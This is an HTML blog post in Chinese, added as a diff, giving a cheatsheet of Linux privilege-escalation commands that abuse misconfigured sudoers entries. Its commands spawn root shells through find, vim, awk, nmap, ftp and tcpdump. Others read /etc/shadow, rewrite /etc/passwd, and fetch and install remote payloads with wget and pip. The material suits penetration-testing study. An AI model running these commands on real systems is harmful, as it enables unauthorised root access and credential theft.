@@ -1,0 +1,451 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="简介sudo用于提升权限到指定用户并执行对应的命令, 在企业生产环境中, sudoers的错误配置到处可见, 本文持续收集可通过sudo提权的指令集合. ps:&#x2F;&#x2F;由于系统文件或开源软件的sudoers配置错误的利用方式较成熟, 因此很多linux系统已经进行相应的内核级限制, 无法直接用于提权, 此时需要开启脑洞实现提权.">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Privilege Escalate With Sudoers">
+<meta property="og:url" content="https://owefsad.github.io/sudoers-get-root-cheatsheet.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="简介sudo用于提升权限到指定用户并执行对应的命令, 在企业生产环境中, sudoers的错误配置到处可见, 本文持续收集可通过sudo提权的指令集合. ps:&#x2F;&#x2F;由于系统文件或开源软件的sudoers配置错误的利用方式较成熟, 因此很多linux系统已经进行相应的内核级限制, 无法直接用于提权, 此时需要开启脑洞实现提权.">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2019-03-26T05:09:49.000Z">
+<meta property="article:modified_time" content="2026-09-21T15:10:33.000Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="privilege_escalation">
+<meta property="article:tag" content="sudoers">
+<meta property="article:tag" content="cheatsheet">
+<meta name="twitter:card" content="summary">
+
+
+<link rel="canonical" href="https://owefsad.github.io/sudoers-get-root-cheatsheet.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/sudoers-get-root-cheatsheet.html","path":"sudoers-get-root-cheatsheet.html","title":"Privilege Escalate With Sudoers"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>Privilege Escalate With Sudoers | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E6%96%87%E7%AB%A0%E7%9B%AE%E5%BD%95"><span class="nav-number">1.</span> <span class="nav-text">文章目录</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#What-is-Sudo"><span class="nav-number">2.</span> <span class="nav-text">What is Sudo?</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#sudo%E6%8F%90%E6%9D%83"><span class="nav-number">3.</span> <span class="nav-text">sudo提权</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#find"><span class="nav-number">3.0.1.</span> <span class="nav-text">find</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#nano"><span class="nav-number">3.0.2.</span> <span class="nav-text">nano</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#vi-vim"><span class="nav-number">3.0.3.</span> <span class="nav-text">vi&#x2F;vim</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#awk"><span class="nav-number">3.0.4.</span> <span class="nav-text">awk</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#less-more-man"><span class="nav-number">3.0.5.</span> <span class="nav-text">less&#x2F;more&#x2F;man</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#wget"><span class="nav-number">3.0.6.</span> <span class="nav-text">wget</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#apache2"><span class="nav-number">3.0.7.</span> <span class="nav-text">apache2</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#nmap"><span class="nav-number">3.0.8.</span> <span class="nav-text">nmap</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#ftp"><span class="nav-number">3.0.9.</span> <span class="nav-text">ftp</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#tcpdump"><span class="nav-number">3.0.10.</span> <span class="nav-text">tcpdump</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#pip"><span class="nav-number">3.0.11.</span> <span class="nav-text">pip</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#zip"><span class="nav-number">3.0.12.</span> <span class="nav-text">zip</span></a></li></ol></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E5%8F%82%E8%80%83%E9%93%BE%E6%8E%A5"><span class="nav-number">4.</span> <span class="nav-text">参考链接</span></a></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/sudoers-get-root-cheatsheet.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="Privilege Escalate With Sudoers | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          Privilege Escalate With Sudoers
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2019-03-26 13:09:49" itemprop="dateCreated datePublished" datetime="2019-03-26T13:09:49+08:00">2019-03-26</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/%E5%AE%89%E5%85%A8%E7%A0%94%E7%A9%B6/" itemprop="url" rel="index"><span itemprop="name">安全研究</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><p>简介<br>sudo用于提升权限到指定用户并执行对应的命令, 在企业生产环境中, sudoers的错误配置到处可见, 本文持续收集可通过sudo提权的指令集合.</p>
+<p>ps:&#x2F;&#x2F;由于系统文件或开源软件的sudoers配置错误的利用方式较成熟, 因此很多linux系统已经进行相应的内核级限制, 无法直接用于提权, 此时需要开启脑洞实现提权.</p>
+<span id="more"></span>
+<h2 id="文章目录"><a href="#文章目录" class="headerlink" title="文章目录"></a>文章目录</h2><ul>
+<li>Whit is Sudo?</li>
+<li>sudo提权</li>
+</ul>
+<h2 id="What-is-Sudo"><a href="#What-is-Sudo" class="headerlink" title="What is Sudo?"></a>What is Sudo?</h2><p>Sudo( su “do” )是一款开源的软件, 运行于<code>*nix</code>系统上, sudo涉及授权账户和被授权账户, 授权账户下发权限到被授权账户上; 被授权账户使用该命令可使用授权权限运行对应的命令, 默认授权账户为root.</p>
+<p>sudo命令依赖于sudo配置, 配置常存储于<code>/etc/sudoers</code>或<code>ldap</code>中, 普通用户可通过<code>sudo -l</code>命令查看是否拥有sudo权限和对应的命令.</p>
+<p><code>sudo -l</code>的结果如下:<br>sudoers配置的内容包括: 命令、用户、用户组、密码四块内容, 本文仅展示最简单的几种:</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 无 sudo 权限</span></span><br><span class="line">对不起，用户 execute 不能在 archlinux 上运行 <span class="built_in">sudo</span>。</span><br><span class="line"></span><br><span class="line"><span class="comment"># root的 sudo权限: sudo执行不需要密码, 且以root权限运行/bin/cat命令</span></span><br><span class="line">(root) NOPASSWD: /bin/cat</span><br><span class="line"><span class="comment"># 运行sudo命令</span></span><br><span class="line">$ <span class="built_in">sudo</span> /bin/cat /etc/shadow</span><br><span class="line"></span><br><span class="line"><span class="comment"># storm的 sudo权限: sudo执行需要密码, 且以storm权限执行</span></span><br><span class="line">(storm) /bin/cat</span><br><span class="line"><span class="comment"># 运行sudo命令式需要添加-u指定用户</span></span><br><span class="line">$ <span class="built_in">sudo</span> -u storm /bin/cat /etc/shadow</span><br></pre></td></tr></table></figure>
+
+<h2 id="sudo提权"><a href="#sudo提权" class="headerlink" title="sudo提权"></a>sudo提权</h2><p>错误的配置<code>/etc/suduers</code>文件可导致提权, 此处记录可利用<code>sudoers</code>错误配置进行提权的命令.</p>
+<ul>
+<li>find</li>
+<li>nano</li>
+<li>vi&#x2F;vim</li>
+<li>man</li>
+<li>awk</li>
+<li>less</li>
+<li>more</li>
+<li>wget</li>
+<li>apache2</li>
+<li>nmap</li>
+<li>ftp</li>
+<li>tcpdump</li>
+<li>pip</li>
+<li>zip</li>
+</ul>
+<h4 id="find"><a href="#find" class="headerlink" title="find"></a>find</h4><p>成熟的利用方法:</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">sudo</span> find /etc/passwd -<span class="built_in">exec</span> /bin/bash \;</span><br></pre></td></tr></table></figure>
+<p>(find_escalate_root)[find.png]</p>
+<p>有些linux系统的find命令虽然设置了suid标志位却无法通过上述方法进行提权, 此时需要考虑用别的方法来进行提权, 如:</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ find /etc/shadow -<span class="built_in">exec</span> <span class="built_in">cat</span> /etc/shadow \;</span><br></pre></td></tr></table></figure>
+<p>(with_suid_escalate_root)[find_suid.png]</p>
+<h4 id="nano"><a href="#nano" class="headerlink" title="nano"></a>nano</h4><p>nano修改文件导致提权的方法很多, 此处以修改<code>/etc/passwd</code>中当前用户的<code>uid</code>、<code>gid</code>值来实现提权.</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 用nano编辑/etc/passwd文件</span></span><br><span class="line">$ <span class="built_in">sudo</span> nano /etc/passwd</span><br><span class="line"><span class="comment"># 修改当前账号的uid、gid均为0</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 用su命令重新切换到当前账号, 即可进入root账号</span></span><br><span class="line">$ su execute</span><br></pre></td></tr></table></figure>
+
+<h4 id="vi-vim"><a href="#vi-vim" class="headerlink" title="vi&#x2F;vim"></a>vi&#x2F;vim</h4><p>vim运行bash命令提权</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># -c: 加载第一个文件后执行 -c参数后的命令</span></span><br><span class="line">$ <span class="built_in">sudo</span> vim -c <span class="string">&quot;/bin/bash&quot;</span></span><br></pre></td></tr></table></figure>
+<p><a href="with_vim_sudoers_escalate_root.png">with_vim_sudoers_escalate_root</a></p>
+<p>有些linux系统的vim设置SUID位后, 无法用上述方法进行提权, 此时可通过vim命令修改<code>/etc/sudoers</code>文件, 增加当前用户的sudo权限实现提权, 也可以通过修改<code>/etc/passwd</code>文件中当前用户的id实现提权.<br>1.编辑<code>/etc/passwd</code>文件<br><a href="with_suid_vim_escalate_root_1.png">with_suid_vim_escalate_root_1</a><br><a href="with_suid_vim_escalate_root_2.png">with_suid_vim_escalate_root_2</a><br><a href="with_suid_vim_escalate_root_3.png">with_suid_vim_escalate_root_3</a><br>2.重新登陆系统获取root权限<br><a href="with_suid_vim_escalate_root_4.png">with_suid_vim_escalate_root_4</a></p>
+<h4 id="awk"><a href="#awk" class="headerlink" title="awk"></a>awk</h4><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">sudo</span> awk <span class="string">&#x27;BEGIN &#123;system(&quot;/bin/bash&quot;)&#125;&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<h4 id="less-more-man"><a href="#less-more-man" class="headerlink" title="less&#x2F;more&#x2F;man"></a>less&#x2F;more&#x2F;man</h4><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 进入man帮助页</span></span><br><span class="line">$ <span class="built_in">sudo</span> man man</span><br><span class="line"><span class="comment"># 直接按下:&quot;!sh&quot;或&quot;!/bin/bash&quot;, 键入回车实现越权或绕过rbash</span></span><br></pre></td></tr></table></figure>
+
+<h4 id="wget"><a href="#wget" class="headerlink" title="wget"></a>wget</h4><p>wget用于下载文件, 可指定保存文件位置, 设置了sudo权限的wget可通过覆盖文件实现提权, 此处以覆盖<code>/root/.ssh/</code>为例, 还可以覆盖<code>/etc/passwd</code></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 下载passwd文件覆盖/etc/passwd</span></span><br><span class="line">$ <span class="built_in">sudo</span> wget http://172.16.88.130/passwd -O /etc/passwd</span><br><span class="line"><span class="comment"># 切换到passwd中的用户</span></span><br><span class="line">$ su hack</span><br></pre></td></tr></table></figure>
+
+<h4 id="apache2"><a href="#apache2" class="headerlink" title="apache2"></a>apache2</h4><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 通过apache2的命令行工具, 无法直接get shell或修改系统文件, 但可读取文件, 通过爆破密码登陆系统.</span></span><br><span class="line">$ <span class="built_in">sudo</span> apache2 -f /etc/shadow</span><br></pre></td></tr></table></figure>
+
+<h4 id="nmap"><a href="#nmap" class="headerlink" title="nmap"></a>nmap</h4><p>1.老版本的nmap具有交互式命令行, 可通过下面的命令提权</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">[execute@archlinux ~]# <span class="built_in">sudo</span> nmap --interactive</span><br><span class="line">nmap&gt; !bash</span><br><span class="line">[root@archlinux ~]#</span><br></pre></td></tr></table></figure>
+
+<p>2.新版本的nmap无交互式命令行, 可通过nse脚本进行提权</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># .nse后缀非必须选项</span></span><br><span class="line">$ <span class="built_in">echo</span> <span class="string">&quot;os.execute(&#x27;/bin/bash&#x27;)&quot;</span> &gt; /tmp/pri.nse &amp;&amp; <span class="built_in">sudo</span> nmap --script=/tmp/pri.nse</span><br></pre></td></tr></table></figure>
+
+<h4 id="ftp"><a href="#ftp" class="headerlink" title="ftp"></a>ftp</h4><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">sudo</span> ftp</span><br><span class="line">ftp&gt; !/bin/bash</span><br></pre></td></tr></table></figure>
+
+<h4 id="tcpdump"><a href="#tcpdump" class="headerlink" title="tcpdump"></a>tcpdump</h4><p>tcpdump用于网络抓包, 参数<code>-z</code>可指定抓包结束后执行的命令, <code>-Z</code>指定使用什么账户来执行(在4.0.0版本中被引入)</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 编写提权exp</span></span><br><span class="line">$ <span class="built_in">echo</span> <span class="string">&quot;(echo &#x27;owefsad&#x27;;sleep 2;echo &#x27;owefsad&#x27;)|passwd&quot;</span>&gt;/tmp/.pri</span><br><span class="line"><span class="comment"># 赋予执行权限</span></span><br><span class="line">$ <span class="built_in">chmod</span> +x /tmp/.pri</span><br><span class="line"><span class="comment"># 抓包提权</span></span><br><span class="line">$ <span class="built_in">sudo</span> tcpdump -<span class="built_in">ln</span> -i eth0 -w /dev/null -W 1 -G 1 -z /tmp/.pri -Z root</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<h4 id="pip"><a href="#pip" class="headerlink" title="pip"></a>pip</h4><p>pip是python安装模块的命令, python中安装模块时可执行操作系统命令, 因此通过构造提权的pip包即可提权.<br>大佬公开的git地址:<a target="_blank" rel="noopener" href="https://github.com/0x00-0x00/FakePip">https://github.com/0x00-0x00/FakePip</a></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">mkdir</span> pri;<span class="built_in">cd</span> pri</span><br><span class="line">$ wget https://raw.githubusercontent.com/0x00-0x00/FakePip/master/setup.py</span><br><span class="line">$ <span class="built_in">sudo</span> pip install . --upgrade --force-reinstall</span><br></pre></td></tr></table></figure>
+
+<h4 id="zip"><a href="#zip" class="headerlink" title="zip"></a>zip</h4><p>zip是从第4篇文章中看到的挑战, 经过翻阅zip说明文档后, 使用下面的简单方法进行提权, 但是zip还有很多有意思的提权, 请在第5篇文章中查看.</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">sudo</span> zip -U /root/original-docs.zip -O /var/lib/extracted-docs.zip -T -TT <span class="string">&#x27;/bin/bash #&#x27;</span></span><br></pre></td></tr></table></figure>
+
+
+<h2 id="参考链接"><a href="#参考链接" class="headerlink" title="参考链接"></a>参考链接</h2><ol>
+<li><a target="_blank" rel="noopener" href="https://www.sudo.ws/">sudo官网介绍</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.sudo.ws/man/1.8.27/sudoers.man.html">sudoers配置详解</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.securitynewspaper.com/2018/04/25/proper-use-sudo-linux-privilege-escalation/">proper-use-sudo-linux-privilege-escalation</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.securusglobal.com/community/2014/03/17/how-i-got-root-with-sudo/">how-i-got-root-with-sudo</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.securusglobal.com/community/2014/05/14/solutions-to-the-sudo-challenge/">solutions-to-the-sudo-challenge</a></li>
+</ol>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/privilege-escalation/" rel="tag"># privilege_escalation</a>
+              <a href="/tags/sudoers/" rel="tag"># sudoers</a>
+              <a href="/tags/cheatsheet/" rel="tag"># cheatsheet</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/linux-find-hacking.html" rel="prev" title="Linux_find_hacking">
+                  <i class="fa fa-angle-left"></i> Linux_find_hacking
+                </a>
+            </div>
+            <div class="post-nav-item">
+                <a href="/privilege-escalate-with-SUID.html" rel="next" title="Privilege Escalate With SUID">
+                  Privilege Escalate With SUID <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+    <div class="comments utterances-container"></div>
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 2017 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">owefsad</span>
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="back-to-top" role="button" aria-label="返回顶部">
+    <i class="fa fa-arrow-up fa-lg"></i>
+    <span>0%</span>
+  </div>
+  <div class="reading-progress-bar"></div>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+<script class="next-config" data-name="utterances" type="application/json">{"enable":true,"repo":"owefsad/blog-comments","issue_term":"pathname","theme":"preferred-color-scheme"}</script>
+<script src="/js/third-party/comments/utterances.js" defer></script>
+<button id="theme-toggle" class="theme-toggle" type="button" aria-label="切换深色模式" aria-pressed="false">
+  <svg class="tt-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" aria-hidden="true">
+    <circle cx="12" cy="12" r="4.2"/>
+    <path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+  </svg>
+  <svg class="tt-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+    <path d="M20.8 13.2A8.6 8.6 0 1 1 10.8 3.2a6.7 6.7 0 0 0 10 10z"/>
+  </svg>
+</button>
+<script class="theme-toggle-script">
+  (function () {
+    var root = document.documentElement;
+    var btn = document.getElementById('theme-toggle');
+    if (!btn) return;
+
+    function apply(mode) {
+      root.setAttribute('data-theme', mode);
+      root.style.colorScheme = mode;
+      btn.setAttribute('aria-pressed', mode === 'dark' ? 'true' : 'false');
+      btn.setAttribute('aria-label', mode === 'dark' ? '切换到浅色模式' : '切换到深色模式');
+    }
+
+    btn.addEventListener('click', function () {
+      var next = root.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+      try { localStorage.setItem('site-theme', next); } catch (e) {}
+      apply(next);
+    });
+
+    var media = window.matchMedia('(prefers-color-scheme: dark)');
+    var onChange = function (e) {
+      var stored = null;
+      try { stored = localStorage.getItem('site-theme'); } catch (err) {}
+      if (!stored) apply(e.matches ? 'dark' : 'light');
+    };
+    if (media.addEventListener) media.addEventListener('change', onChange);
+    else if (media.addListener) media.addListener(onChange);
+  })();
+</script>
+
+</body>
+</html>
